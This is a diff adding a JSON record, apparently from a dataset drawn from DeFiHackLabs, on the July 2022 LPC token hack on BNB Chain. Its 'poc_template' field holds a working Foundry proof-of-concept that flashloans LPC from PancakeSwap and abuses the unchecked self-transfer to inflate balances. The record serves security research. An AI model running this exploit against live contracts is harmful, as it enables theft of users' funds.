@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20220725_lpc",
+  "slug": "lpc_businesslogicfl",
+  "vuln_type": "Business Logic Flaw : Incorrect recipient balance check, did not check sender!=recipient in transfer",
+  "protocol_name": "LPC",
+  "attack_date": "2022-07-25",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LPC - Business Logic Flaw : Incorrect recipient balance check, did not check sender!=recipient in transfer - Lost: 178 BNB (~45,715 US$) - Lost: 178 BNB (~45,715 US$)",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : 178 BNB (~ 45,715 US$)\n// Attacker : 0xd9936EA91a461aA4B727a7e3661bcD6cD257481c\n// AttackContract : 0xcfb7909b7eb27b71fdc482a2883049351a1749d7\n// Txhash : 0x0e970ed84424d8ea51f6460ce6105ab68441d4450a80bc8d749fdf01e504ed8c\n\n// @Info\n// LPC Contract : https://bscscan.com/address/0x1e813fa05739bf145c1f182cb950da7af046778d#code#L1240\n\n// @NewsTrack\n// PANews : https://www.panewslab.com/zh_hk/articledetails/uwv4sma2.html\n// Beosin Alert : https://twitter.com/BeosinAlert/status/1551535854681718784\n\nCheatCodes constant cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\naddress constant attacker = 0xd9936EA91a461aA4B727a7e3661bcD6cD257481c;\naddress constant LPC = 0x1E813fA05739Bf145c1F182CB950dA7af046778d;\naddress constant pancakePair = 0x2ecD8Ce228D534D8740617673F31b7541f6A0099;\n\ncontract Exploit is Test {\n    function setUp() public {\n        cheat.createSelectFork(\"bsc\", 19_852_596);\n        cheat.label(LPC, \"LPC\");\n        cheat.label(pancakePair, \"PancakeSwap LPC/USDT\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"LPC balance\", IERC20(LPC).balanceOf(address(this)), 18);\n\n        console.log(\"Get LPC reserve in PancakeSwap...\");\n        (uint256 LPC_reserve,,) = IPancakePair(pancakePair).getReserves();\n        emit log_named_decimal_uint(\"\\tLPC Reserve\", LPC_reserve, 18);\n\n        console.log(\"Flashloan all the LPC reserve...\");\n        uint256 borrowAmount = LPC_reserve - 1; // -1 to avoid trigger INSUFFICIENT_LIQUIDITY\n        bytes memory data = unicode\"⚡💰\";\n        IPancakePair(pancakePair).swap(borrowAmount, 0, address(this), data);\n        console.log(\"Flashloan ended\");\n\n        emit log_named_decimal_uint(\"LPC balance\", IERC20(LPC).balanceOf(address(this)), 18);\n        console.log(\"\\nNext transaction will swap LPC to USDT\");\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        console.log(\"\\tSuccessfully borrow LPC from PancakeSwap\");\n        uint256 LPC_balance = IERC20(LPC).balanceOf(address(this));\n        emit log_named_decimal_uint(\"\\tFlashloaned LPC\", LPC_balance, 18);\n\n        console.log(\"\\tExploit...\");\n        for (uint8 i; i < 10; ++i) {\n            console.log(\"\\tSelf transfer... Loop %s\", i);\n            IERC20(LPC).transfer(address(this), LPC_balance);\n        }\n\n        console.log(\"\\tPayback flashloan...\");\n        uint256 paybackAmount = amount0 / 90 / 100 * 10_000; // paybackAmount * 90% = amount0  --> fee = 10%\n        IERC20(LPC).transfer(pancakePair, paybackAmount);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-07/LPC_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "178 BNB (~45,715 US$)"
+  }
+}
